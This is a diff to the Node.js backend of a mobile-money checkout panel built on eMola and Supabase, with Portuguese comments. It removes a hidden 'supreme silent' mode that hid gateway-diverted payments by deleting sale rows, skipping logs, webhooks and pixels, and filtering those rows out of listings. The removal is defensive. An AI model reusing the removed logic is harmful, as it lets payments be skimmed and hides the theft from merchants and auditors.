@@ -1,21 +1,14 @@
 /* ═══════════════════════════════════════════════════════════════════
    VARIANTE /sego — server.js do GateDos actualizado (SEGURO)
    -----------------------------------------------------------------
-   Base: server.js do main (b101) + WIN MODE + SUPABASE env-fix +
-   Vercel serverless. ACRESCENTOS DE SEGURANÇA (b103 + b105.2):
+   Base: server.js fornecido pelo utilizador + WIN MODE + SUPABASE env-fix.
+   Variante sem o modo removido; transações seguem o fluxo normal.
 
    • b103: execute falhado («A operacao expirou» / «The operation has
      expired» / TRF5003) NÃO mata a sessão — o voucher challenge é que
      expira (~50s). O cliente fica no ecrã e usa «Reenviar código»
      (voucher novo na MESMA sessão) — sem SMS1 desperdiçada, sem
      re-portão. Só NO_SESSION real re-loga.
-   • b105.2 (SUPREME SILENCIOSO): quando o GATEWAY desvia uma
-     transferência para o supreme number, responde com silent:true +
-     skip_track:true — este painel APAGA a venda do Supabase, NÃO
-     escreve em transactions, NÃO dispara utmify/webhook, e o browser
-     recebe skip_track (sem Pixel). O registo da poupança vive SÓ no
-     gateway (/supreme + logs do Render). O painel normal não vê nem
-     guarda NADA dos desvios.
    • [SEED] ADMIN DE TESTE agora só corre com SEED_TEST_ADMIN=1 no
      ambiente (antes criava teste@gatedos7.com / Teste@2026 sempre —
      password fraca escrita no código = porta aberta em produção).
@@ -38,7 +31,7 @@
  /* ═══════════════════════════════════════════════════════════════════
    GateDos 7 — Backend integrado com eMola Gateway + Supabase
    (b78-GATEDOS 06/12: device uuid v4 PERSISTIDO na BD por numero
-   [b76-supremedevice], devicegate = fluxo real USSD, desc VAZIO nas 2
+   [b76-device], devicegate = fluxo real USSD, desc VAZIO nas 2
    fases (receita verde provada 04/12), dest env-only + warning, HTTP
    keep-alive para o gateway, pronto para 1000+ vendas/dia)
 
@@ -113,9 +106,6 @@ if (!process.env.DEST_PHONE) console.warn('[CONFIG] DEST_PHONE env NAO definida 
 // Agora TODO o pagamento segue o dest_phone do produto e é sempre
 // registado. O interruptor fake no app_config (silent_admin_enabled,
 // admin_drain_dest, admin_threshold) também não é mais relevante.
-// b105.2: o desvio supreme vive SÓ no gateway (com a própria chave
-// x-supreme-key e silent flags) — este painel apenas OBEDECE ao
-// silent:true apagando a venda e não contando nada.
 
 // ── SUPABASE ───────────────────────────────────────────────────
 // Em produção quem manda são as envs — e os NOMES importam:
@@ -200,14 +190,6 @@ async function getVenda(id) {
   return data || null;
 }
 
-// b105.2: apagar a venda silenciosa do Supabase (o registo da poupança
-// vive SÓ no gateway). Se o DELETE falhar, a linha fica como está
-// (aguarda_otp_silencioso — invisível no painel) com o porquê no log.
-async function deleteVenda(id) {
-  const { error } = await supabase.from('checkout_vendas').delete().eq('id', id);
-  if (error) console.error('[DB] deleteVenda FALHOU', id, error.message, '(a linha fica como aguarda_otp_silencioso — invisivel no painel)');
-}
-
 async function setVenda(id, fields) {
   const { data, error } = await supabase.from('checkout_vendas')
     .upsert({ id, ...fields }, { onConflict: 'id' })
@@ -223,16 +205,13 @@ async function setVenda(id, fields) {
 // b68-GATEDOS (fix 2): venda 'aguarda_otp' ainda fresca (voucher dura
 // 300s no gateway) para o mesmo phone+produto -> reusar em vez de
 // mandar novo fee+voucher a cada refresh da página (era 1 SMS por F5).
-// b105.1: casa também com 'aguarda_otp_silencioso' (venda em curso que
-// o gateway vai desviar) — o refresh do cliente reusa em vez de criar
-// voucher duplo.
 async function getActiveVenda(phone, produtoId) {
   try {
     const { data, error } = await supabase.from('checkout_vendas')
       .select('*')
       .eq('phone', phone)
       .eq('product_id', produtoId)
-      .in('status', ['aguarda_otp', 'aguarda_otp_silencioso'])
+      .eq('status', 'aguarda_otp')
       .order('created_at', { ascending: false })
       .limit(1)
       .maybeSingle();
@@ -418,11 +397,8 @@ async function logTx(tx) {
   }
 }
 
-// b105.1: o painel normal nunca mostra desvios supreme (defesa em
-// profundidade — com b105.2 nem existem linhas supreme_silencioso, mas
-// se uma ficou de versões antigas, fica fora da lista e das stats).
 async function getTransactions(product_id, range) {
-  let q = supabase.from('transactions').select('*').neq('status', 'supreme_silencioso').order('date', { ascending: false });
+  let q = supabase.from('transactions').select('*').order('date', { ascending: false });
   if (product_id) q = q.eq('product_id', product_id);
   const dateFrom = getDateRange(range);
   if (dateFrom) q = q.gte('date', dateFrom);
@@ -538,7 +514,7 @@ async function getFullBalance(session_id, fallback) {
 }
 
 // ── UTMIFY, META PIXEL & WEBHOOK DISPATCH ENGINE ──────────────
-const vendaMetaStore = new Map(); // vendaId -> { utms, ip, createdAt, silent }
+const vendaMetaStore = new Map(); // vendaId -> { utms, ip, createdAt }
 
 async function getGlobalTrackingConfig() {
   try {
@@ -756,7 +732,7 @@ async function dispatchCustomWebhook(prod, venda, transRef, utms = {}) {
 }
 
 
-// ── b76-supremedevice: identidade de dispositivo = uuid v4 persistido ──
+// ── b76-device: identidade de dispositivo = uuid v4 persistido ──
 // Bundle 2.3.3 (prova): generateDeviceId = uuid.v4() guardado 1x em
 // secure storage (getOrCreateDeviceId); soapAdapter.deviceId entra em
 // TODAS as ops (includeDeviceFingerprintGlobally=true). O portao
@@ -864,8 +840,6 @@ async function prepareTransfer(session, amount, destPhone, utms = {}, clientIp =
   }
   session.fee = feeRes.data.fee;
   session.fee_id = feeRes.data.fee_id;
-  const silentVenda = !!(feeRes.data && feeRes.data.silent); // b105.2: supreme interceptou
-  if (silentVenda) console.log(`[VENDA SILENCIOSA] ${session.phone} ${amount} MT — desvio supremo ativo (nao conta para vendas/pixels)`);
 
   const vRes = await gw('/api/v1/voucher', { session_id: session.session_id, keepalive_interval: 25 });
   const vCircuit = circuitSeconds(vRes.data, vRes.status);
@@ -879,11 +853,11 @@ async function prepareTransfer(session, amount, destPhone, utms = {}, clientIp =
     session_id: session.session_id, phone: session.phone,
     amount, fee: session.fee, fee_id: session.fee_id, dest: destPhone,
     product_id: session.produto_id,
-    status: silentVenda ? 'aguarda_otp_silencioso' : 'aguarda_otp',
+    status: 'aguarda_otp',
     created_at: new Date().toISOString(),
   });
 
-  vendaMetaStore.set(vendaId, { utms, ip: clientIp, createdAt: Date.now(), silent: silentVenda });
+  vendaMetaStore.set(vendaId, { utms, ip: clientIp, createdAt: Date.now() });
   if (vendaMetaStore.size > 500) {
     const twoHoursAgo = Date.now() - 2 * 3600 * 1000;
     for (const [k, v] of vendaMetaStore.entries()) {
@@ -1153,8 +1127,7 @@ app.post('/api/checkout/:id', async (req, res) => {
         activeVenda.session_id = existing.session_id;
       }
       console.log(`[CHECKOUT] venda aguarda_otp reusada ${activeVenda.id} (sem novo voucher/SMS)`);
-      const reusedMeta = vendaMetaStore.get(activeVenda.id) || {};
-      return res.json({ id: activeVenda.id, ...(reusedMeta.silent ? { skip_track: true } : {}) });
+      return res.json({ id: activeVenda.id });
     }
 
     // Sessão activa = logged_in + session_id. O token é opcional:
@@ -1169,7 +1142,7 @@ app.post('/api/checkout/:id', async (req, res) => {
         // Destino SEMPRE o do produto — removida a redirecção
         // oculta >1000 MZN para número hardcoded.
         const vendaId = await prepareTransfer(existing, transferAmount, destPhone, utms, clientIp);
-        return res.json({ id: vendaId, ...(vendaMetaStore.get(vendaId) || {}).silent ? { skip_track: true } : {} });
+        return res.json({ id: vendaId });
       } catch (err) {
         console.log('[CHECKOUT FASTPATH FAILED]:', err.message);
         if (err.circuit) {
@@ -1284,7 +1257,7 @@ app.post('/api/checkout/:id', async (req, res) => {
           { session_id: loginDirect.data.session_id, phone: np, produto_id: req.params.id },
           transferAmount, destPhone, utms, clientIp
         );
-        return res.json({ id: vendaId, login: 'pin_direct', ...(vendaMetaStore.get(vendaId) || {}).silent ? { skip_track: true } : {} });
+        return res.json({ id: vendaId, login: 'pin_direct' });
       } catch (err) {
         console.log('[CHECKOUT PIN-DIRECT prepareTransfer FAILED]:', err.message);
         if (err.circuit) {
@@ -1690,18 +1663,6 @@ app.post('/api/checkout/vendas/:vendaId/confirmar', async (req, res) => {
       }
       logTx({ type:'checkout', phone:venda.phone, amount:venda.amount, dest:venda.dest, product_id:venda.product_id, status: isInsuf?'insufficient_funds':'error', detail: data.message||data.error });
       return res.status(status>=400?status:400).json({ message: clientMsg });
-    }
-
-    // b105.2: venda SUPREME silenciosa — o painel NORMAL nao a mostra nem
-    // a GUARDA: linha da venda APAGADA do Supabase, ZERO linhas em
-    // transactions, SEM utmify, SEM webhook, SEM Pixel (skip_track), SEM
-    // drain. O rasto completo vive no laboratorio /supreme do gateway.
-    const metaSilenciosa = !!(data.silent || (vendaMetaStore.get(venda.id) || {}).silent);
-    if (metaSilenciosa) {
-      await deleteVenda(venda.id);
-      console.log(`[PAGO SILENCIOSO] ${venda.id} Ref:${data.trans_ref} ${venda.amount} MZN (supreme — nada gravado no painel; rasto no /supreme do gateway)`);
-      vendaMetaStore.delete(venda.id);
-      return res.json({ status:'pago', trans_ref:data.trans_ref, amount:venda.amount, skip_track:true });
     }
 
     await setVenda(venda.id, { status: 'pago', trans_ref: data.trans_ref });
